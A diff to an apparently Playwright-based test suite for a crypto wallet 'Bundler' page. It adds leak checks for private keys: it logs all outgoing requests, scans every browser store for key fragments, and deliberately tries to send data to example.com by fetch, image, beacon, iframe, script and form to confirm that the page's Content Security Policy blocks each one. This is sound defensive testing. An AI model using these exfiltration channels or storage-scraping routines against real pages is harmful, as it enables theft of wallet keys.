@@ -157,6 +157,38 @@ const whyNot = async (page, since) => {
   log(`     after ${Math.round((Date.now() - since) / 1000)} s; ${times.size ? [...times].map(([x, n]) => `${n} x "${x}"`).join(", ") : "no wallet says that it failed"}`);
 };
 
+// ── a wallet's key never leaves the page (owner 2026-12-23: "so safe and cannot be leaked") ──
+/** Pieces of a secret, as it is written, packed as base64 and as a number: whatever carries 24 signs of it in a row has one of them. */
+const piecesOf = (secret) => {
+  const h = String(secret).replace(/^0x/i, "").toLowerCase(), at = [0, 1, 2], pack = (b) => at.map((n) => Buffer.concat([Buffer.alloc(n), b]).toString("base64").slice(4, 28));
+  return { hex: [...Array(Math.floor((h.length - 8) / 8)).keys()].map((i) => h.slice(i * 8, i * 8 + 16)), as: [...pack(Buffer.from(h, "hex")), ...pack(Buffer.from(h)), BigInt(`0x${h}`).toString().slice(0, 24)] };
+};
+/** How many of these secrets (their pieces) stand in this text, whole or in part. */
+const secretsIn = (text, pieces) => { const low = text.toLowerCase(), plain = text.replace(/-/g, "+").replace(/_/g, "/"); return pieces.filter((p) => p.hex.some((x) => low.includes(x)) || p.as.some((x) => plain.includes(x))).length; };
+/** Everything this browser sends from now on: the address, what is in it, what stands above it. */
+const listen = (c, pg) => {
+  const ear = { n: 0, said: new Map(), hosts: () => [...new Set(ear.said.values())].filter(Boolean).sort(), with: (pieces) => [...ear.said].filter(([all]) => secretsIn(all, pieces) > 0).map(([, host]) => host) };
+  const add = (u, all) => { let to = u; try { to = decodeURIComponent(u); } catch { /* as it is */ } ear.n++; ear.said.set(`${u}\n${to}\n${all}`, /^(https?|wss?):/.test(u) ? new URL(u).host : ""); };
+  const on = (r) => add(r.url(), `${r.postDataBuffer()?.toString("latin1") ?? ""}\n${JSON.stringify(r.headers())}`), line = (w) => { add(w.url(), ""); w.on("framesent", (f) => add(w.url(), String(f.payload))); };
+  c.on("request", on); pg.on("websocket", line);
+  ear.stop = () => { c.off("request", on); pg.off("websocket", line); ear.said.clear(); };
+  return ear;
+};
+/** All that a browser keeps of a page, and all that stands in it: its stores, cookies, databases, address, text and fields. */
+const keptBy = (pg) => pg.evaluate(async () => {
+  const out = [JSON.stringify([{ ...localStorage }, { ...sessionStorage }]), document.cookie, window.name, JSON.stringify(history.state ?? null), location.href, document.documentElement.outerHTML, ...[...document.querySelectorAll("input,textarea")].map((e) => e.value)];
+  const hex = (b) => [...b].map((x) => x.toString(16).padStart(2, "0")).join(""), plain = (v) => JSON.stringify(v, (_, x) => (x instanceof ArrayBuffer ? hex(new Uint8Array(x)) : ArrayBuffer.isView(x) ? hex(new Uint8Array(x.buffer, x.byteOffset, x.byteLength)) : x instanceof Map || x instanceof Set ? [...x] : typeof x === "bigint" ? String(x) : x));
+  for (const d of (await indexedDB.databases?.()) ?? []) {
+    const db = await new Promise((r) => { const q = indexedDB.open(d.name); q.onsuccess = () => r(q.result); q.onerror = q.onblocked = () => r(null); });
+    for (const s of db?.objectStoreNames ?? []) out.push(plain(await new Promise((r) => { const q = db.transaction(s).objectStore(s).getAll(); q.onsuccess = () => r(q.result); q.onerror = () => r([]); })) ?? "");
+    db?.close();
+  }
+  for (const n of "caches" in window ? await caches.keys() : []) for (const q of await (await caches.open(n)).keys()) out.push(q.url);
+  return out.join("\n");
+});
+/** The real clipboard, and the keys a person presses. */
+const pasteInto = async (pg, field, words) => { await pg.evaluate((w) => navigator.clipboard.writeText(w), words); await field.focus(); await pg.keyboard.press("ControlOrMeta+V"); };
+
 async function brandCheck(page, name) {
   // visible text only: comments, script bodies and hidden metadata are not what a visitor reads
   const text = await page.evaluate(() => document.body.innerText);
@@ -2262,6 +2294,10 @@ async function main() {
     log(`NOTE Bundler: the desk as first shown: ${deskText.slice(0, 600)}`);
     check(!/Robinhood|BNB Chain|Base\b|Monad|Solana|Starknet|Sui\b|Aptos|TON\b/.test(deskText), "Bundler: no other chain is offered on the desk");
     await shot(page, "bundler");
+    // (from here on every request is written down; what the wallets' keys are is known at the end, and then they are looked through)
+    const ear = listen(ctx, page), secrets = [], barred = [];
+    page.on("console", (m) => { if (/Content Security Policy/i.test(m.text())) barred.push(m.text().replace(/\s+/g, " ").slice(0, 220)); });
+    await ctx.grantPermissions(["clipboard-read", "clipboard-write"], { origin: new URL(BASE).origin });
     // THE FULL ROUND on the fork: unlock, fund, buy, reload and unlock again, sell, sweep; balances read from the chain
     try {
       const FEE_WALLET = "0xa6274c9b22C127143B201294EDdc51C344444444";
@@ -2312,6 +2348,7 @@ async function main() {
       // (the keys are read here only to derive their addresses; none is printed)
       {
         let early = false;
+        const asked = () => page.evaluate(() => window.__inkAsked || []), n0 = (await asked()).length;
         const seen = () => { early = true; };
         page.on("download", seen);
         await desk.getByRole("button", { name: "Export keys", exact: true }).click();
@@ -2319,12 +2356,15 @@ async function main() {
         await sure.waitFor({ timeout: 10_000 });
         await page.waitForTimeout(700);
         page.off("download", seen);
-        check(!early && (await desk.getByText("Whoever has this file has the wallets.").count()) === 1, "Bundler export: the first press writes nothing down, it says what the file is");
+        const said = await asked();
+        check(!early && said.length === n0 + 1 && said.at(-1) === said[0] && (await desk.getByText("Whoever has this file has the wallets.").count()) === 1, `Bundler export: the first press writes nothing down: the wallet signs once more, and the page says what the file is (${said.length - n0} asked)`);
         const [dl] = await Promise.all([page.waitForEvent("download", { timeout: 30_000 }), sure.click()]);
         const rows = require("fs").readFileSync(await dl.path(), "utf8").trim().split("\n");
         const { privateKeyToAccount } = require("viem/accounts");
         const pairs = rows.slice(1).map((r) => r.split(","));
         check(rows[0] === "address,private_key" && pairs.length === N && pairs.every(([a, k], i) => a === ws[i] && privateKeyToAccount(k.trim()).address.toLowerCase() === a.toLowerCase()), `Bundler export: the file lists the ${N} wallets in order and each key controls its address (${dl.suggestedFilename()})`);
+        // (the text a wallet signs opens all of them: its signature is as secret as the keys)
+        secrets.push(...pairs.map(([, k]) => k.trim()), await rpc("personal_sign", [said[0], ME]));
       }
 
       const sends = (a) => pub.getTransactionCount({ address: a }), sent0 = await Promise.all(ws.map(sends));
@@ -2486,18 +2526,29 @@ async function main() {
       const there = () => waitFor(async () => { const l = await names(); return same(l) ? l : null; }, 60_000, "the imported wallets on the list").catch(names);
       await page.goto(`${BASE}/ink/bundle?token=${token}`, { waitUntil: "networkidle" });
       await desk.locator("[data-ink-own-open]").click({ timeout: 60_000 });
-      const field = desk.locator("[data-ink-own-keys]"), go = desk.locator("[data-ink-own-go]");
+      const field = desk.locator("[data-ink-own-keys]"), go = desk.locator("[data-ink-own-go]"), waits = () => desk.locator("[data-ink-own-held]").getAttribute("data-ink-own-held", { timeout: 5_000 }).catch(() => "0");
+      secrets.push(...keys);
       await field.fill(own.join("\n"));
       const no = (await desk.locator("[data-ink-own-no]").innerText({ timeout: 10_000 }).catch(() => "")).trim();
       check(/address/i.test(no) && (await go.isDisabled()), `Bundler import: a list of addresses is not taken for keys, and the page says so ("${no}")`);
-      await field.fill(keys.join("\n"));
-      const how = await field.evaluate((e) => ({ dots: getComputedStyle(e).webkitTextSecurity, off: [e.autocomplete, e.spellcheck].join() }));
-      check(how.dots === "disc" && how.off === "off,false" && /^Import 2 wallets$/.test((await go.innerText()).trim()), `Bundler import: two pasted keys are counted and shown as dots only (${JSON.stringify(how)}, "${(await go.innerText()).trim()}")`);
+      await field.fill("");
+      await pasteInto(page, field, keys.join("\n"));
+      const n = await waits(), how = await field.evaluate((e) => ({ dots: getComputedStyle(e).webkitTextSecurity, off: [e.autocomplete, e.spellcheck].join(), stands: e.value.length }));
+      check(n === "2" && how.dots === "disc" && how.off === "off,false" && how.stands === 0 && /^Import 2 wallets$/.test((await go.innerText()).trim()), `Bundler import: two pasted keys are counted, and neither stands in the field (${n} read, ${JSON.stringify(how)}, "${(await go.innerText()).trim()}")`);
+      // closed without an import, nothing of them waits there; typed in one go they are taken out of the field all the same
+      await desk.locator("[data-ink-own-open]").click(); await desk.locator("[data-ink-own-open]").click();
+      const gone = (await desk.locator("[data-ink-own-held]").count()) === 0;
+      await field.fill(keys[0]); const one = [await waits(), (await field.inputValue()).length];
+      await pasteInto(page, field, keys.join("\n")); const two = await waits();
+      check(gone && one.join() === "1,0" && two === "2", `Bundler import: "Close" lets go of what was not imported, and a key put in twice counts once (${gone ? "gone" : "still there"}, ${one.join(" in the field with length ")}, then ${two})`);
       await go.click();
       const got = await there();
       check(same(got), `Bundler import: both wallets stand on the list, marked as imported (${got.join(", ") || "none"})`);
-      const plain = await page.evaluate((ks) => { const all = JSON.stringify([{ ...localStorage }, { ...sessionStorage }]).toLowerCase(); return ks.filter((k) => all.includes(k.slice(2).toLowerCase())).length; }, keys);
-      check(plain === 0 && (await desk.locator("[data-ink-own-keys]").count()) === 0, `Bundler import: no key lies readable in the browser's storage, and the field is gone (${plain} readable)`);
+      const all = await keptBy(page), plain = secretsIn(all, secrets.map(piecesOf));
+      check(plain === 0 && (await desk.locator("[data-ink-own-keys]").count()) === 0, `Bundler import: none of ${secrets.length} secrets lies readable in the browser's stores, databases, cookies or in the page, and the field is gone (${plain} readable in ${Math.round(all.length / 1024)} KB)`);
+      await desk.locator("[data-ink-own-clip]").click({ timeout: 10_000 }).catch(() => {});
+      const clip = await waitFor(async () => (await page.evaluate(() => navigator.clipboard.readText())) === "", 10_000, "the clipboard empty").catch(() => false);
+      check(!!clip, "Bundler import: afterwards one press empties the clipboard the keys were copied to");
       // fund, buy and sell with these two alone
       await press("Imported");
       await desk.getByLabel("Amount per wallet").fill("0.02");
@@ -2521,6 +2572,11 @@ async function main() {
       await desk.getByRole("button", { name: /Unlock bundle wallets/i }).click({ timeout: 60_000 });
       const back = await there();
       check(same(back), `Bundler import: after a reload the wallet's signature brings both back (${back.join(", ") || "none"})`);
+      await press("Lock");
+      const shut = await waitFor(async () => (await names()).length === 0 && (await desk.getByRole("button", { name: /Unlock bundle wallets/i }).count()) === 1, 10_000, "the desk locked").catch(() => false);
+      await desk.getByRole("button", { name: /Unlock bundle wallets/i }).click({ timeout: 20_000 });
+      const anew = await there();
+      check(!!shut && same(anew), `Bundler: "Lock" takes every wallet off the page at once, and only the wallet's signature brings them back (${shut ? "locked" : "still open"}, then ${anew.length})`);
       const before = await Promise.all(own.map(eth));
       await press("Imported"); await press("100%"); await press("Sell");
       const left = await each((a) => bal(token, a), (h) => h === 0n, "the imported wallets' sales");
@@ -2542,6 +2598,56 @@ async function main() {
       const kept = await page.evaluate(() => Object.entries({ ...localStorage }).filter(([k, v]) => k.startsWith("ink:bundle:own:") && /"ct"/.test(v)).length);
       check((await names()).length === 0 && kept === 0, `Bundler import: once forgotten they are off the list and out of the browser (${kept} kept)`);
     } catch (e) { check(false, `Bundler import: the round with imported wallets ran to the end (${String(e?.message ?? e).slice(0, 300)})`); }
+    // What went out all that time, and what the page's own rule lets out
+    if (token) try {
+      const A = require("viem/accounts"), out = ear.with(secrets.map(piecesOf)), hosts = ear.hosts(), sent = ear.n;
+      const may = new Set([new URL(BASE).host, new URL(RPC).host, "rpc-gel.inkonchain.com", "rpc-qnd.inkonchain.com", "ink.gateway.tenderly.co", "ink.drpc.org", "cdn.dexscreener.com"]), odd = hosts.filter((h) => !may.has(h));
+      check(secrets.length >= 23 && sent > 100 && out.length === 0, `Keys: ${sent} requests left the Bundler while ${secrets.length} secrets were in it, and none carries one, whole or in part (${out.join(", ") || "none"})`);
+      check(odd.length === 0, `Keys: the Bundler speaks to this site and to Ink's nodes, and to nobody else (${hosts.join(", ")}${odd.length ? `; not meant: ${odd.join(", ")}` : ""})`);
+      check(barred.length === 0, `Keys: nothing the Bundler itself does is refused by its page's rule (${barred.slice(0, 3).join(" | ") || "nothing"})`);
+      const ruleOf = async (path) => (await fetch(`${BASE}${path}`)).headers.get("content-security-policy") ?? "", rule = await ruleOf("/ink/bundle"), usual = await ruleOf("/ink/terminal");
+      check(/(^|; )default-src 'self';/.test(rule) && /; connect-src 'self' /.test(rule) && !/connect-src/.test(usual) && !/[ ]\*|https?:[ ;]/.test(rule), `Keys: the Bundler's page comes with a rule of its own on where it may send (${rule.slice(0, 60)}...)`);
+      await page.goto(`${BASE}/ink/bundle?token=${token}`, { waitUntil: "networkidle" });
+      const tried = await page.evaluate(async () => {
+        const seen = [], to = "https://example.com/", put = (e) => { document.body.append(e); return e; };
+        document.addEventListener("securitypolicyviolation", (e) => seen.push(e.effectiveDirective));
+        const asked = await fetch(`${to}?k=1`, { mode: "no-cors" }).then(() => "went", () => "refused"), seenPic = await new Promise((r) => { const i = new Image(); i.onload = () => r("went"); i.onerror = () => r("refused"); i.src = `${to}k.png?k=1`; });
+        try { navigator.sendBeacon(`${to}b`, "k"); } catch { /* refused */ }
+        const frame = put(document.createElement("iframe")); frame.src = to;
+        const code = put(document.createElement("script")); code.src = `${to}k.js`;
+        const form = put(document.createElement("form")); form.method = "post"; form.action = to; form.submit();
+        await new Promise((r) => setTimeout(r, 1_000)); for (const e of [frame, code, form]) e.remove();
+        return { asked, seenPic, seen: [...new Set(seen)].sort() };
+      });
+      const all = ["connect-src", "form-action", "frame-src", "img-src", "script-src-elem"].every((d) => tried.seen.includes(d));
+      check(tried.asked === "refused" && tried.seenPic === "refused" && all && page.url().startsWith(BASE), `Keys: a program that got into the Bundler's page could not send them to a place of its own: question, picture, frame, script and form are refused (${tried.asked}, ${tried.seenPic}, ${tried.seen.join(", ")})`);
+      // A key in the wrong field: as it is pasted, and as a phone's keyboard puts it in
+      const stray = A.generatePrivateKey(), its = [piecesOf(stray)], from = ear.n, told = page.getByText("That looks like a private key, so it was left out.");
+      for (const [what, path, sel, ready] of [
+        ["the Bundler's token field", "/ink/bundle", "[data-ink-bundle-desk] input", null],
+        ["the terminal's search", "/ink/terminal", "[data-ink-term-search]", null],
+        ["the bridge's list of wallets", "/ink/bridge", "#ib-list", () => page.locator('[data-ink-bridge-who="many"]').click({ timeout: 30_000 })],
+        ["the launch form's wallets", "/ink/launch", '[data-ink-bundle] input[placeholder="0x wallet"]', async () => { await openAdvanced(page); await page.locator("[data-ink-bundle] summary").click(); await page.getByRole("button", { name: "Add a wallet" }).click(); }],
+      ]) {
+        await page.goto(`${BASE}${path}`, { waitUntil: "networkidle" });
+        if (ready) await ready();
+        const f = page.locator(sel).first();
+        await f.waitFor({ timeout: 60_000 });
+        await f.fill("");
+        await pasteInto(page, f, stray);
+        const said = await told.first().waitFor({ timeout: 5_000 }).then(() => true, () => false), pasted = await f.inputValue();
+        await page.keyboard.insertText(stray);
+        const put = await f.inputValue();
+        await f.fill(stray.slice(2));
+        await page.waitForTimeout(1_500);
+        const filled = await f.inputValue(), stays = secretsIn(await keptBy(page), its);
+        check(said && [pasted, put, filled].every((v) => v === "") && stays === 0, `Keys: a private key does not stay in ${what}, and the page says so (${said ? "said" : "not said"}; left of it: ${[pasted, put, filled].map((v) => v.length).join(", ")} signs; ${stays} kept)`);
+      }
+      await page.evaluate(() => navigator.clipboard.writeText(""));
+      const went = ear.with(its);
+      check(went.length === 0, `Keys: nor does it go anywhere from there (${ear.n - from} requests, ${went.length} with it)`);
+    } catch (e) { check(false, `Keys: the look at what leaves the page ran to the end (${String(e?.message ?? e).slice(0, 300)})`); }
+    ear.stop();
   });
 
   await section("Portfolio", async () => {
@@ -2712,7 +2818,7 @@ async function main() {
     await shot(page, "airdrop");
   });
 
-  const real = errors.filter((e) => !/favicon|Failed to load resource|WebSocket|ERR_CONNECTION_REFUSED|geckoterminal|coingecko|dexscreener|relay\.link|li\.quest|across\.to|circle\.com|blockscout|explorer\.inkonchain/i.test(e));
+  const real = errors.filter((e) => !/favicon|Failed to load resource|WebSocket|ERR_CONNECTION_REFUSED|geckoterminal|coingecko|dexscreener|relay\.link|li\.quest|across\.to|circle\.com|blockscout|explorer\.inkonchain|example\.com/i.test(e)); // (example.com: what the Bundler's page is made to refuse, on purpose)
   check(real.length === 0, `no page errors (${real.length})${real.length ? ": " + real.slice(0, 5).join(" | ") : ""}`);
   // The dev's own launches (owner 2026-12-21: "30% airdrop only for dev"). On a pad that carries the rule, a pool launch
   // sent straight from the dev's wallet keeps 30% of the supply there, in the launch transaction, and only the bought
@@ -2773,7 +2879,8 @@ async function main() {
       const want = pooled ? await onChain(t) : [...tape].sort((a, b) => a.time - b.time).at(-1)?.priceBase;
       const said = await waitFor(async () => { const x = (await get(`/api/token/${t}?chain=ink-mainnet`)).token; return x?.priceBase > 0 ? x.priceBase : null; }, 60_000, `the ${kind} token's price`).catch(() => 0);
       check(want > 0 && Math.abs(said / want - 1) < 0.005, `Tokens from before: the ${kind} token shows the chain's price (site ${said}, chain ${want})`);
-      const liq = await waitFor(async () => { const m = (await get(`/api/token/${t}/market?chain=ink-mainnet`)).market; return m?.liquidityBase > 0 ? m : null; }, 60_000, `the ${kind} token's liquidity`).catch(() => null);
+      const liq = await waitFor(async () => { const m = (await get(`/api/token/${t}/market?chain=ink-mainnet`)).market; return m && (pooled ? m.liquidityBase > 0 : typeof m.liquidityBase === "number" && !(m.unread ?? []).some((u) => /liquidity/i.test(u))) ? m : null; }, 60_000, `the ${kind} token's liquidity`).catch(() => null);
+      // (a curve holds what its buyers paid and have not taken out again: since the evening of 2026-12-23 that is nothing here, and nothing is what the site must say)
       check(!!liq, `Tokens from before: the ${kind} token's liquidity is read (${liq ? `${liq.liquidityBase} base, ${liq.holders} holders` : "not read"})`);
       await page.goto(`${BASE}/ink/token/${t}`, { waitUntil: "networkidle" });
       await page.locator('input[aria-label^="Amount of"]').first().waitFor({ timeout: 60_000 });
